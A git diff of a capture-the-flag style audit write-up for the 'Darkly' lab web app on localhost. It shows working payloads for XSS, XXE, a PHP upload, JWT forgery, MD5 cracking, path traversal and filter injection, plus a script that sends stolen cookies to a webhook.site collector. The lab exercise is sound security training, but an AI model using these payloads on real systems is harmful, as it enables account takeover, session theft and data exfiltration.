@@ -1,26 +1,19 @@
 # Darkly — Complete Web Security Audit (Walk-through)
 
-A single combined write-up of the whole engagement. Each entry below jumps to its section.
-
-The subject hides 19 vulnerabilities and 10 flags, split in two: **mandatory** asks
-for 6 flags (4 via a privilege-escalation chain up to administrator, 2 of choice)
-across 10 explained vulnerabilities, and **bonus** asks for 4 more flags (10 total)
-across 5 more vulnerabilities. Breaches 01–10 below cover the mandatory part (all
-10 flags recovered, more than the 6 required); breaches 11–19 cover the bonus part
-(nine weaknesses explained with no flag, more than the 5 required).
+Combined write-up of the audit. Each entry below jumps to its section.
 
 ## Table of Contents
 
-  - [Reconnaissance & interaction](#as-always-first-thing-first-we-must-interact-with-the-web-app-so-we-can-get-all-the-recon-to-retrieve-the-vulns)
+  - [Reconnaissance](#reconnaissance)
   - [First vulnerability -- BAC (Broken Access Control)](#first-vulnerability----bac-broken-access-control)
   - [Second vulnerability -- File Upload via Account Takeover (Student account)](#second-vulnerability----file-upload-via-account-takeover-student-account)
   - [Third vulnerability -- Stored XSS (Cross Site Scripting)](#third-vulnerability----stored-xss-cross-site-scripting)
-  - [Fourth vulnerability --  Insecure Password Reset](#fourth-vulnerability-----insecure-password-reset)
+  - [Fourth vulnerability -- Insecure Password Reset](#fourth-vulnerability----insecure-password-reset)
   - [Fifth vulnerability -- hidden api endpoint](#fifth-vulnerability----hidden-api-endpoint)
   - [Sixth vulnerability -- Mass Assignment](#sixth-vulnerability----mass-assignment)
   - [Seventh vulnerability -- XXE leading to SSRF](#seventh-vulnerability----xxe-leading-to-ssrf)
   - [Eighth vulnerability -- Privilege Escalation via PocketBase](#eighth-vulnerability----privilege-escalation-via-pocketbase)
-  - [Ninth vulnerability -- Local File Inclusion or known as LFI.](#ninth-vulnerability----local-file-inclusion-or-known-as-lfi)
+  - [Ninth vulnerability -- Local File Inclusion (LFI)](#ninth-vulnerability----local-file-inclusion-lfi)
   - [Tenth vulnerability -- CSRF (Cross-Site Request Forgery)](#tenth-vulnerability----csrf-cross-site-request-forgery)
 - [Bonus part — additional vulnerabilities (no flag required)](#bonus-part--additional-vulnerabilities-no-flag-required)
   - [Eleventh vulnerability -- Reflected XSS (Newsletter)](#eleventh-vulnerability----reflected-xss-newsletter)
@@ -35,25 +28,30 @@ across 5 more vulnerabilities. Breaches 01–10 below cover the mandatory part (
 - [Summary](#summary)
 
 ---
-## as always, first thing first we must interact with the web app so we can get all the recon to retrieve the vulns:
+## Reconnaissance
+
+The application is reachable at `http://localhost:4942`. The unauthenticated
+session is a guest. Visible surfaces include sign-in, forum, and agenda.
 
 <p align="center">
   <img src="images/general/interaction.png" alt="App Screenshot" width="800">
 </p>
 
-so here we are seeing a sign in, with forum and agenda and other staff, while my role is just a guest. lets see whats in the robots.txt
+`robots.txt` lists several disallowed endpoints.
 
 <p align="center">
   <img src="images/general/recon1.png" alt="App Screenshot" width="800">
 </p>
 
-now we have something, the robots.txt disallowing the valueable endpoints but first we need to see as a guest what we can do, is there something broken? let's find out. i went to the forum and i noticed something about student, staff...
+The forum also exposes student and staff content to a guest.
 
 ## First vulnerability -- BAC (Broken Access Control)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](01-broken-access-control-idor/explanation.md)
 
-i clicked to scheduled maintenance, and there is view profile. as guest i can see internal data of a user, and the first flag:
+A forum post titled “scheduled maintenance” contains a **View profile** link.
+As a guest, that link opens another user’s internal profile and returns the
+first flag:
 
 ```text
 Flag: FLAG{1d0r_ur_pr0f1l3_1s_m1n3}
@@ -63,41 +61,29 @@ Flag: FLAG{1d0r_ur_pr0f1l3_1s_m1n3}
   <img src="01-broken-access-control-idor/Resources/idor3.png" alt="App Screenshot" width="800">
 </p>
 
-here it shows that RBAC or BAC (Broken Access Control) is a mandatory part in the security of web, as an unauthenticated user i can see data that i shouldn't know. also it the bac it should also protects between user and user in sensitive data like (emails, private num, address home ...) or private note like in this example that Only visible to wil — supposedly, lets move on to the second vuln.
+The profile includes a private note labelled “Only visible to wil”. The server
+serves the object to an unauthenticated requester.
 
 ## Second vulnerability -- File Upload via Account Takeover (Student account)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](02-unrestricted-file-upload/explanation.md)
 
-after looking everything in the platform as guest there is nothing left us, so we need to trigger the sign in and and see what actually can we make, my thinking went to password reset flow, in the same page `/forum` we can see a student that reclaiming he is not changing the password, my eyes in this specific target.
+A student post on `/forum` describes a password-reset issue. The IDOR from
+breach 01 exposes that student’s email. The reset flow accepts a request for
+that email and allows the password to be changed from the reset page, without
+proof that the requester controls the mailbox.
 
-as my previous vulnerability, i can see profiles as a guest that means his email shown publicly.
+After login as the student, `/profile` exposes an avatar upload. The server
+does not validate MIME type, extension, or file content. A PHP payload is
+accepted:
 
-now we know his email, only step left is the password to login, lets try to forget password and see the logic backend how it handles, is it magic link, sspr, or another method
-
-if we click sent.
-
-we can edit the password, and thats a problem because of Token generation: When you requested a reset, the system generated a unique, hidden security "token" (a long string of characters).
-
-The system embedded that token into the button or link sent to your email, Clicking that link proved to the system that you own the email address associated with the account, Because your identity was verified by the link, the system opened this specific web page to let you overwrite the old password directly, so we are in.
-
-after i am in, we successfully takeover account student which previously will have restricted access, but we discovery new things, as `/agenda`
-
-or in `/forum` we can create post or search for something.
-
-or we can edit the profile user, we should look for something we can interact with server like reverse shell.
-
-so actually we can upload an avatar to the server, this means we have a connection. but are they checking the parsing or no.
-
-so we created a basic reverse shell in php:
-
-``` text
+```text
 cat << 'EOF' > payload.php
 <?php echo system('id'); ?>
 EOF
 ```
 
-after we uploaded, it works and we get the flag:
+Uploading the file executes it and returns the flag:
 
 <p align="center">
   <img src="02-unrestricted-file-upload/Resources/ato11.png" alt="App Screenshot" width="700">
@@ -107,22 +93,20 @@ after we uploaded, it works and we get the flag:
 Flag: FLAG{unr3str1ct3d_upl0ad_g0_brrr}
 ```
 
-Note that the script is just a mimic to the real scenarios how reverse shell works, the connection i make is just an example. i checked in my terminal and i didnt receive any shell, the vulnerability shows you how reverse shell works only.
+The payload only runs `id` to prove code execution. It is not a reverse shell.
 
 ## Third vulnerability -- Stored XSS (Cross Site Scripting)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](03-stored-xss/explanation.md)
 
-back to `Forum` there is option to make a new post, new post has a title and a content, and they mention there is a automated bot checking every new post
+The forum allows a new post with a title and content. A hint states:
 
-and there is a hint:
-``` text
+```text
 🛡️ Every new post is opened by our automated moderation bot for review, usually within a minute.
 ```
 
-so it comes to my mind this is an xss and its obviously a stored one cuz of the target, and its the bot, so i went to comment on other blog and try to xss.
-
-so here we found xss, but how can we retrieve the flag? here it came an idea to let the bot visit a webhook so we can steal his cookies, if we can get his cookies then we can get his account. so i tried to create a webhook in the `webhook.site`, so i make a simple script here:
+User-controlled forum content is stored and later rendered in the bot’s
+browser. A cookie-stealing script is posted, with a collector on `webhook.site`:
 
 ```text
 <script>
@@ -132,7 +116,8 @@ fetch(webhookUrl + "?c=" + encodeURIComponent(victimCookies));
 </script>
 ```
 
-after that the bot will visit the link, and then we can get his cookies, and we found the flag:
+The bot renders the post, the collector receives its cookies, and the flag is
+recovered:
 
 <p align="center">
   <img src="03-stored-xss/Resources/sxss5.png" alt="App Screenshot" width="700">
@@ -141,23 +126,22 @@ after that the bot will visit the link, and then we can get his cookies, and we 
 ```text
 Flag: FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}
 ```
-## Fourth vulnerability --  Insecure Password Reset
+
+## Fourth vulnerability -- Insecure Password Reset
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](04-insecure-password-reset/explanation.md)
 
-back to password flow, in the `/forum`, a student named `benjamin` posted a public "PSA" outing the bug on himself: the reset link worked instantly with no email, the token was just sitting in the URL, and it's literally `md5(email)` — he even says once you're in, "your account recovery code is just sitting there on your profile settings page." he basically told us the vuln AND where the flag is.
+On `/forum`, a student named `benjamin` posted a public PSA: the reset link
+worked with no email, the token was in the URL, and the token is `md5(email)`.
+The same post states that the account recovery code is on the profile settings
+page.
 
-so we take `benjamin`'s email (public, from breach 01) and request a reset for his account.
+`benjamin`’s email is public from breach 01. A reset is requested for that
+account. The token in the reset URL equals `md5(benjamin's email)`. A new
+password is set with the forged token, and the session is then `benjamin`.
 
-and its indeed! they let me to reset the password, so likely the server doesnt check the url is front side what checks it, if we decode the token or encode it the email to md5 we will see the same value.
-
-and if we encode `benjamin`'s email to md5 its the same value as in the url.
-
-so we will continue and we put a new password and we successed, logged in as `benjamin`.
-
-we got in, but where is the flag, where it could be?
-
-`benjamin` already told us: profile settings, account recovery code. so we go to `/profile/me/settings` and, exactly as he said, there's a box literally labelled "Account recovery code" — and we found it:
+`/profile/me/settings` contains a field labelled “Account recovery code”, which
+is the flag:
 
 <p align="center">
   <img src="04-insecure-password-reset/Resources/forpass7.png" alt="App Screenshot" width="600">
@@ -167,15 +151,13 @@ we got in, but where is the flag, where it could be?
 Flag: FLAG{r3s3t_t0k3n_w4s_just_md5_lol}
 ```
 
-let's move on the next vulnerability.
-
 ## Fifth vulnerability -- hidden api endpoint
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](05-hidden-api-endpoint/explanation.md)
 
-in this section we will discover the importance of endpoints or API specifically, i went back to robots.txt, and i found endpoints are disallowed, some of them were foribdden, some of them are redirections, not exists
-
-but one of them is public and it shouldn't be, and its `/api/grades`, i access to it and found it:
+`robots.txt` lists disallowed endpoints. Several return 403, redirects, or
+404. `/api/grades` is public and returns data, including the flag, to an
+unauthenticated client:
 
 <p align="center">
   <img src="05-hidden-api-endpoint/Resources/api2.png" alt="App Screenshot" width="700">
@@ -189,23 +171,22 @@ Flag: FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](06-mass-assignment/explanation.md)
 
-i love this one, in this vulnerability we will see if can manipulate roles or not, as student role my hands are tight, i can do anything else, so we need a higher role.
+A student session has limited privileges. The next role is campus staff.
+`/staff` indicates that `PATCH /api/profile` can be used.
 
-our target is the next role, campus staff. i saw earlier a hint in the `/staff` endpoint:
-
-they said we can try `PATCH /api/profile`. i used Burp Repeater to edit the request: change the path to `/api/profile`, switch the method to `PATCH`, and add a body that sets our role. here is the final payload:
+Burp Repeater is used to change the path to `/api/profile`, switch the method
+to `PATCH`, and send a body that sets the role:
 
 <p align="center">
   <img src="06-mass-assignment/Resources/ma7.png" alt="App Screenshot" width="800">
 </p>
 
-the server returns 200 OK and we are now staff campus. let's open the dashboard:
+The server returns 200 OK. The session is now campus staff. The staff
+dashboard contains the flag:
 
 <p align="center">
   <img src="06-mass-assignment/Resources/ma10.png" alt="App Screenshot" width="800">
 </p>
-
-we found the flag.
 
 ```text
 Flag: FLAG{just_p4tch_y0ur_0wn_r0l3_lol}
@@ -215,12 +196,12 @@ Flag: FLAG{just_p4tch_y0ur_0wn_r0l3_lol}
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](07-xxe-to-ssrf/explanation.md)
 
-back to agenda, where we need to make a payload in xml file to find remaining flags, but the vulnerability method i dont know which one, is it xxe to rce or xxe to sqli, or xxe to reverse shell... 
-it was a bit misleading but after i got the hint inside the `/staff/dashboard`, it was all about server side request forgery. the staff dashboard also points at PocketBase on `localhost:8090`.
+A hint on `/staff/dashboard` points to server-side request forgery. The same
+dashboard links to PocketBase on `localhost:8090`. `/internal/config` returns
+403 when requested directly.
 
-the interesting endpoint is `/internal/config`, but browsing it directly returns 403.
-
-so we tried to do xml external entity can leads to server side request forgery, we made a simple payload in xml,they are already giving us the expected format. so the payload is:
+The agenda accepts XML. An external entity is defined to fetch the internal
+endpoint:
 
 ```xml
 <?xml version="1.0"?>
@@ -235,13 +216,12 @@ so we tried to do xml external entity can leads to server side request forgery, 
 </agenda>
 ```
 
-so we uploaded the xml external entity, and it works!
+The uploaded document is parsed server-side and the internal config is
+returned:
 
 <p align="center">
   <img src="07-xxe-to-ssrf/Resources/xxetossrf6.png" alt="App Screenshot" width="800">
 </p>
-
-- response:
 
 ```json
 {"jwt_secret":"42network","pb_admin_email":"admin@42network.local",
@@ -253,21 +233,21 @@ so we uploaded the xml external entity, and it works!
 Flag: FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}
 ```
 
-we secured a flag. and notice that we got also credentials of pocketbase:
+The same response leaks PocketBase admin credentials:
 
 ```json
 "pb_admin_email":"admin@42network.local",
 "pb_admin_password":"Darkly42Admin!"
 ```
-That's what we will focus on the next vulnerability.
 
 ## Eighth vulnerability -- Privilege Escalation via PocketBase
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](08-privilege-escalation-pocketbase/explanation.md)
 
-so after i logged in as admin from the leaked credentials, i found so much data: every user, every collection, and the ability to edit roles.
+The leaked credentials grant admin access to PocketBase. The admin console
+exposes every user and collection, and records can be edited, including roles.
 
-i searched the collections and went to `internal_audit`, where the flag was:
+The `internal_audit` collection contains the flag:
 
 <p align="center">
   <img src="08-privilege-escalation-pocketbase/Resources/pea6.png" alt="App Screenshot" width="800">
@@ -277,48 +257,51 @@ i searched the collections and went to `internal_audit`, where the flag was:
 Flag: FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}
 ```
 
-we found the flag, and 2 are left let's hunt them.
-
-## Ninth vulnerability -- Local File Inclusion or known as LFI.
+## Ninth vulnerability -- Local File Inclusion (LFI)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](09-lfi-path-traversal/explanation.md)
 
-looking back to the endpoint `/project`, the page source mentions `/projects/download` and `faq_darkly.pdf`. `/etc/passwd` returns 403, and a naive traversal returns 404. the useful clue is in the `/backup` response headers:
+The `/project` page source mentions `/projects/download` and `faq_darkly.pdf`.
+`/etc/passwd` returns 403, and a naive traversal returns 404. The `/backup`
+response headers disclose the backup layout:
+
 ```text
 x-backup-schedule: daily@03:00
 x-backup-dest: localhost:/opt/pocketbase/pb_data
 x-backup-exclude: data/private_notes.txt
 x-last-backup: 2024-12-01T03:00:00Z
 ```
-so the flag is likely in `private_notes.txt`. a first traversal attempt is forbidden, but adjusting the depth works:
+
+The excluded file is `private_notes.txt`. A first traversal attempt is
+forbidden. Adjusting the traversal depth resolves the file and returns the
+flag:
 
 <p align="center">
   <img src="09-lfi-path-traversal/Resources/lfi8.png" alt="App Screenshot" width="800">
 </p>
 
-okay we hit the jackpot!!!!! we found the flag.
-
 ```text
 Flag: FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}
 ```
-
-Let's move on the next vulnerability.
 
 ## Tenth vulnerability -- CSRF (Cross-Site Request Forgery)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](10-csrf-origin-validation/explanation.md)
 
-last one, and the hint said `csrf origin`, then `CSRF cookie set to Samesite=lax`, then `POST /profile/me/settings`, so i went step by step on those three.
+Hints point to CSRF, a `SameSite=Lax` cookie, and `POST /profile/me/settings`.
 
-first, login normally as `jdoe` (our foothold account since vuln #2) and grab the request in Burp to see the session cookie attributes:
+After login as `jdoe`, the session cookie attributes are:
 
 ```text
 set-cookie: session=eyJhbGciOiJIUzI1NiIs...; Path=/; SameSite=lax
 ```
 
-no `Secure`, no `HttpOnly`, and `SameSite=lax`. that made me think first of the classic Lax bypass: convert the state-changing request from POST to GET, since Lax still lets the cookie ride along on a top-level cross-site GET navigation. so i tested `GET /profile/me/settings?first_name=x&...` — dead end, the route only renders the page on GET, it never applies the update. so that bypass is closed here.
+The cookie has no `Secure` or `HttpOnly` flag, and `SameSite=lax`. Converting
+the state-changing request to `GET /profile/me/settings?first_name=x&...` does
+not apply the update: GET only renders the page.
 
-so i went back to basics: does the server even check who is asking? i went to `/profile/me/settings` (the form that updates `first_name`, `last_name`, `campus`), sent it to Repeater, and just added a completely fake `Origin` header pointing to a random domain i don't own:
+`POST /profile/me/settings` updates `first_name`, `last_name`, and `campus`.
+The request is replayed in Repeater with a forged `Origin` header:
 
 <p align="center">
   <img src="10-csrf-origin-validation/Resources/csrf_origin2.png" alt="App Screenshot" width="900">
@@ -333,7 +316,7 @@ Cookie: session=<jdoe's session>
 first_name=CSRF_ORIGIN_TEST&last_name=Doe&campus=Wilcity
 ```
 
-and it just... worked. 302 back to the settings page, and the flag was sitting right there in the redirect:
+The server returns 302 to the settings page. The flag is in the redirect:
 
 ```text
 location: /profile/me/settings?csrf_flag=FLAG%7Bcsrf_4ny_0r1g1n_1s_w3lc0m3%7D
@@ -343,49 +326,57 @@ location: /profile/me/settings?csrf_flag=FLAG%7Bcsrf_4ny_0r1g1n_1s_w3lc0m3%7D
 Flag: FLAG{csrf_4ny_0r1g1n_1s_w3lc0m3}
 ```
 
-no `Origin`/`Referer` validation, no CSRF token in the form, nothing. the only thing sitting between an attacker and this endpoint is the browser's own `SameSite=Lax` cookie policy — which is a *client-side* mitigation, not something the server actually enforces itself.
+The endpoint has no `Origin`/`Referer` check and no CSRF token. The only
+control in front of it is the browser’s `SameSite=Lax` cookie policy.
 
-**one honest caveat, because i actually tested it instead of assuming:** i built the textbook exploit — an auto-submitting HTML `<form method="POST">` hosted on a different origin — and drove it in a real Chromium browser against the live app, with the victim's session cookie already set, exactly like a real attacker's page would be visited by a logged-in victim. Result: the browser withheld the `session` cookie on that cross-site POST (that's `SameSite=Lax` doing exactly its job) and the request bounced straight to `/login`, no update happened. so the *naive* "share this HTML page and wait" version of this attack does **not** work against a fully up-to-date browser.
+A cross-origin auto-submitting HTML `<form method="POST">` was also tested in
+Chromium with the victim session already set. The browser withheld the
+`session` cookie on that cross-site POST, and the request was redirected to
+`/login`. The naive hosted-form version of the attack does not work against a
+current browser.
 
-that doesn't make the finding fake, it just means the real risk lives in the gap `SameSite=Lax` doesn't cover: the server has zero defense-in-depth of its own. anything that gets a request to this endpoint with the cookie attached but from a forged origin — a compromised/attacker-controlled subdomain (same-site, so the cookie rides along regardless of Lax), an older or non-compliant browser/webview, a proxy or malicious extension that replays captured requests, or simply an attacker with any means of directly issuing the HTTP request (which is exactly how we captured the flag) — sails right through, because the app never actually checks `Origin`. that's the whole joke in the flag: `csrf_4ny_0r1g1n_1s_w3lc0m3`, any origin is welcome, because nobody's checking.
-
-that's all 10 flags. from an unauthenticated IDOR all the way to a stored XSS, an insecure MD5 reset token, a leaked API, a self-service mass assignment, an XXE-to-SSRF that leaked admin creds, a PocketBase privesc, an LFI via a backup path, and finally a CSRF endpoint with no server-side origin checks at all. moral of the story across basically every single one of these: never trust the client, and never let a single security control (a cookie flag, a `robots.txt` disallow, a frontend check) be the *only* thing standing between a user and someone else's data.
+The remaining risk is any request that reaches the endpoint with the cookie
+attached and a forged origin: a same-site attacker-controlled subdomain, an
+older or non-compliant browser or webview, a proxy or extension that replays
+captured requests, or a direct HTTP client. The application does not check
+`Origin`.
 
 ---
 
 # Bonus part — additional vulnerabilities (no flag required)
 
-> The subject requires, for the bonus, **5 more vulnerabilities** on top of the 10 mandatory ones (one of which — at least — exposes no flag). The nine weaknesses numbered 11-19 below were all confirmed live against `localhost:4942` / `localhost:8090`, as distinct instances. None of them are needed to become administrator, and (in this build) none of them mint a new `FLAG{...}` token — they are the "weaknesses that expose no flag" the subject talks about. Together with the ten flagged breaches above, they bring the audit to **19 explained vulnerabilities — exactly the subject's stated platform-wide total**.
-
 ## Eleventh vulnerability -- Reflected XSS (Newsletter)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](11-reflected-xss/explanation.md)
 
-The `/newsletter` page echoes the `email` parameter **straight back, unescaped**, into the "subscribed with:" success banner. The developers even argue about it in the HTML source:
+The `/newsletter` page echoes the `email` parameter unescaped into the
+“subscribed with:” success banner. HTML comments on the page discuss the
+missing escaping:
 
 ```html
 <!-- wil: the "subscribed with: ___" banner echoes your email straight back. sophie: unescaped?? wil: define "unescaped". -->
 <!-- emilie: someone subscribed with a <script> tag last week. wil: bold of them. it worked. -->
 ```
 
-The subscribe form `POST`s to `/newsletter`, which 302-redirects to `/newsletter?email=<your input>&msg=subscribed`, and the banner is rendered from that query string. The `<input value="...">` attribute is HTML-escaped, but the banner `<div>` is **not**.
+The subscribe form `POST`s to `/newsletter`, which 302-redirects to
+`/newsletter?email=<input>&msg=subscribed`. The banner is rendered from that
+query string. The `<input value="...">` attribute is HTML-escaped. The banner
+`<div>` is not.
 
-Exploit (open in a browser while logged in):
+Exploit, opened in a browser while logged in:
 
 ```text
 http://localhost:4942/newsletter?email=<script>alert(document.cookie)</script>&msg=subscribed
 ```
 
-The script executes and pops the victim's session cookie. Reproduced in the browser — the alert shows the full `session=...` JWT.
-
-- **Impact:** arbitrary JavaScript in a victim's session. Combined with the missing `HttpOnly` flag (see vuln #17), a crafted newsletter link sent to a higher-privileged user steals their session token.
-- **Remediation:** context-aware output encoding (HTML-escape the banner exactly like the input `value`); never build HTML from raw request parameters; add a strict `Content-Security-Policy`.
+The script executes and displays the session cookie.
 
 ## Twelfth vulnerability -- Open Redirect
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](12-open-redirect/explanation.md)
 
-The footer "42.tech" / "Intra" links go through a redirector that trusts an attacker-controlled URL:
+The footer “42.tech” / “Intra” links go through a redirector that trusts an
+attacker-controlled URL:
 
 ```bash
 curl -s -D - "http://localhost:4942/redirect?next=https://evil.example.com"
@@ -393,18 +384,21 @@ curl -s -D - "http://localhost:4942/redirect?next=https://evil.example.com"
 # location: https://evil.example.com
 ```
 
-`next` is followed to any external host (protocol-relative `//evil.com` works too). Only the `next` parameter is honoured.
-
-- **Impact:** phishing / credential harvesting under a trusted domain; can be chained with OAuth/token flows to leak secrets to an attacker origin.
-- **Remediation:** allow-list of internal paths only; reject absolute/scheme/`//` URLs; if external links are needed, show an interstitial and sign the target.
+`next` is followed to any external host. Protocol-relative `//evil.com` also
+works. Only the `next` parameter is honoured.
 
 ## Thirteenth vulnerability -- Weak & leaked JWT signing secret → session forgery
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](13-jwt-weak-secret-forgery/explanation.md)
 
-The application signs its session cookie with **HS256** using the secret `42network`. That secret is (a) trivially guessable and (b) leaked twice — base64 in Wil's maintenance forum post (`dmFsaWRhdGlvbl9rZXk9NDJuZXR3b3Jr` → `validation_key=42network`) and in the XXE-leaked `/internal/config` (`jwt_secret`).
+The application signs its session cookie with HS256 using the secret
+`42network`. The secret is guessable and leaked twice: base64 in Wil’s
+maintenance forum post (`dmFsaWRhdGlvbl9rZXk9NDJuZXR3b3Jr` →
+`validation_key=42network`) and in the XXE-leaked `/internal/config`
+(`jwt_secret`).
 
-Proof the real cookie verifies against it, and forging a session that **impersonates another user**:
+The real cookie verifies against that secret. A forged session can impersonate
+another user:
 
 ```python
 import hmac, hashlib, base64, json
@@ -417,16 +411,20 @@ sig = b(hmac.new(b"42network", f"{h}.{p}".encode(), hashlib.sha256).digest())
 print(f"session={h}.{p}.{sig}")
 ```
 
-**Mechanism (verified):** the server *does* validate the HS256 signature — an `alg:none`, wrong-key, or unsigned token is rejected (302 → `/login`). But it reads the effective role from the **database record identified by `sub`**, and *ignores* the `role` claim in the token. So the exploit is not "set `role:god`" (that field is decorative) — it is **forging a validly-signed token for any `sub`** to become that user with no password. Impersonating `sub=k1asdfeditojrb4` (wil, staff) or `sub=enplwhu8jfo56oi` (sophie, god) returns `200` on `/admin` and `/staff/dashboard`. Because the signing key is both guessable and leaked, this is a full authentication bypass to any account.
-
-- **Impact:** complete authentication/authorization bypass — become any user at any privilege level without credentials.
-- **Remediation:** use a long, random, secret-managed signing key (never commit/leak it); rotate it; prefer server-side sessions or short-lived asymmetric (RS256) tokens; never expose it via config endpoints.
+The server validates the HS256 signature. An `alg:none`, wrong-key, or
+unsigned token is rejected (302 → `/login`). The effective role is read from
+the database record identified by `sub`. The `role` claim in the token is
+ignored. The exploit forges a validly signed token for any `sub`. Impersonating
+`sub=k1asdfeditojrb4` (wil, staff) or `sub=enplwhu8jfo56oi` (sophie, god)
+returns 200 on `/admin` and `/staff/dashboard`.
 
 ## Fourteenth vulnerability -- Weak passwords + exposed MD5 password hints (Cryptographic / Auth failure)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](14-weak-passwords-md5-hints/explanation.md)
 
-Every user record carries a `pw_hint` field that is just the **unsalted MD5 of the password**, and it is readable (via the IDOR/PocketBase exposure). Cracking against `rockyou.txt`:
+Every user record carries a `pw_hint` field that is the unsalted MD5 of the
+password. The field is readable through the IDOR / PocketBase exposure.
+Cracking against `rockyou.txt`:
 
 ```python
 import hashlib
@@ -441,16 +439,17 @@ for w in open("rockyou.txt","rb"):
 # benjamin => b3njamin!
 ```
 
-`benjamin:b3njamin!` is accepted by PocketBase (`/api/collections/users/auth-with-password`), confirming the hint == the real password.
-
-- **Impact:** account takeover of any user whose password is weak; unsalted MD5 offers no protection against rainbow tables.
-- **Remediation:** never store a password "hint" that is derived from the password; hash passwords with bcrypt/argon2 (salted, slow); enforce password strength.
+`benjamin:b3njamin!` is accepted by PocketBase
+(`/api/collections/users/auth-with-password`), which confirms that the hint
+matches the real password.
 
 ## Fifteenth vulnerability -- PocketBase filter injection (NoSQL-style injection)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](15-pocketbase-filter-injection/explanation.md)
 
-`/api/grades?student=<id>` builds a PocketBase filter string from the parameter without sanitisation, so filter syntax can be injected. The forum `search` parameter is injectable the same way.
+`/api/grades?student=<id>` builds a PocketBase filter string from the parameter
+without sanitisation. Filter syntax can be injected. The forum `search`
+parameter is injectable the same way.
 
 ```bash
 # normal: one student's grades
@@ -458,22 +457,19 @@ curl -s "http://localhost:4942/api/grades?student=z4p1cnx47mfy50f"
 
 # injection: dump ALL grades regardless of student
 curl -s --get "http://localhost:4942/api/grades" --data-urlencode 'student=x" || "1"="1'
-#                                                                       ^ breaks out of the filter
 
 # forum search returns every post when the filter is broken out of
 curl -s --get "http://localhost:4942/forum" --data-urlencode 'search=zzz" || "1"="1'   # 13/13 posts
 ```
 
-`/api/docs-internal` even documents the sink: `"flag field accessible via GET /api/grades?student={id}"`.
-
-- **Impact:** authorization bypass on record filtering; an attacker can enumerate other users' records and, via relation traversal in the filter, reach fields they should not see.
-- **Remediation:** never concatenate user input into filter strings; use PocketBase parameterised filters (`filter="student={:id}", {"id": ...}`); enforce collection API rules server-side.
+`/api/docs-internal` documents the sink:
+`"flag field accessible via GET /api/grades?student={id}"`.
 
 ## Sixteenth vulnerability -- Sensitive data / schema disclosure & BOLA
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](16-sensitive-data-disclosure-bola/explanation.md)
 
-Several endpoints leak information that should be internal:
+Several endpoints leak information that should stay internal:
 
 ```bash
 # 1) Internal API schema: writable fields, role enum, and the injection hint
@@ -486,16 +482,14 @@ curl -s -H "Cookie: session=<any valid session>" \
 # 3) XXE-reachable localhost config (see vuln #7) leaks jwt_secret + PB admin creds
 ```
 
-`/api/docs-internal` hands an attacker the exact mass-assignment field list and the grades injection point; `/api/users/{id}` breaks object-level authorization (it returns fields PocketBase's own list rule would hide).
-
-- **Impact:** roadmap for every other attack (which fields to mass-assign, where to inject) plus direct disclosure of private notes / password hints of other users.
-- **Remediation:** remove internal/debug documentation endpoints from production; enforce per-object authorization on `/api/users/{id}` (return only the caller's own private fields); keep secrets out of any reachable config route.
+`/api/docs-internal` exposes the mass-assignment field list and the grades
+injection point. `/api/users/{id}` returns private fields for any id.
 
 ## Seventeenth vulnerability -- Security misconfiguration (verbose headers, non-HttpOnly cookie, exposed admin console)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](17-security-misconfiguration/explanation.md)
 
-Multiple hardening failures, none of which yield a flag but each of which weakens the platform:
+Several hardening failures weaken the platform:
 
 ```bash
 curl -s -D - -o /dev/null "http://localhost:4942/"
@@ -504,22 +498,23 @@ curl -s -D - -o /dev/null "http://localhost:4942/"
 # x-42-internal: campus=paris                  <- internal metadata
 curl -s -D - -o /dev/null "http://localhost:4942/backup"
 # x-backup-dest: localhost:/opt/pocketbase/pb_data
-# x-backup-exclude: data/private_notes.txt     <- the exact LFI target for flag #9
+# x-backup-exclude: data/private_notes.txt     <- the LFI target for flag #9
 ```
 
 Additional items:
-- **Session cookie is not `HttpOnly`** — `document.cookie` returns the JWT (proven with vuln #11), so any XSS steals the session. (Confirmed by sophie's own TODO: "migrate session cookie to httponly=true — ticket #4201".)
-- **PocketBase admin UI is reachable** at `http://localhost:8090/_/` and, combined with the leaked admin creds (vuln #7→#8), gives full DB control.
-- Verbose framework/version banners aid targeted exploitation.
-
-- **Impact:** information leakage that shortcuts almost every other breach in this report; XSS-to-account-takeover made trivial by the missing cookie flags.
-- **Remediation:** strip `X-Powered-By`/custom `X-*` headers in production; set session cookies `HttpOnly`, `Secure`, `SameSite=Strict`; never expose the admin console to untrusted networks; remove debug/backup metadata headers.
+- The session cookie is not `HttpOnly`. `document.cookie` returns the JWT
+  (shown in vuln #11), so XSS can steal the session.
+- The PocketBase admin UI is reachable at `http://localhost:8090/_/`. Combined
+  with the leaked admin credentials (vuln #7 → #8), this gives full database
+  control.
+- Framework and version banners disclose the stack.
 
 ## Eighteenth vulnerability -- Vulnerable & Outdated Components (OWASP A06)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](18-outdated-components/explanation.md)
 
-The stack advertises its exact versions and the team documents having **disabled a security library on purpose**:
+The stack advertises exact versions. A deploy log states that a security
+library was disabled:
 
 ```bash
 curl -s -D - http://localhost:4942/ | grep -i "server\|x-powered"
@@ -534,17 +529,18 @@ v1.3.4 — wil — "disabled defusedxml temporarily" (that was 6 months ago)
 v1.3.7 — emilie reported: replace stdlib xml.etree with defusedxml
 ```
 
